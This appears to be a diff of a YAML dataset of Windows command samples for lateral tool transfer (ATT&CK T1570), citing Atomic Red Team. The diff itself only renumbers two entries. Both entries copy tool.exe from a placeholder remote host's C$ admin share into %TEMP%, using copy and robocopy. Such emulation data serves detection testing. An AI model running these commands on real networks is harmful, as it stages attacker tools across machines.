         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1570/T1570.md
     samples:
       - type: cmd
-        id: 14-32
+        id: 14-51
         label: 管理共有からツールを取得
         text: copy /y "\\{{RHOST}}\C$\Windows\Temp\tool.exe" "%TEMP%\tool.exe"
       - type: cmd
-        id: 14-33
+        id: 14-52
         label: robocopyでツールを取得
         text: robocopy.exe \\{{RHOST}}\C$\Windows\Temp %TEMP% tool.exe /R:1 /W:1
   - phase: 15
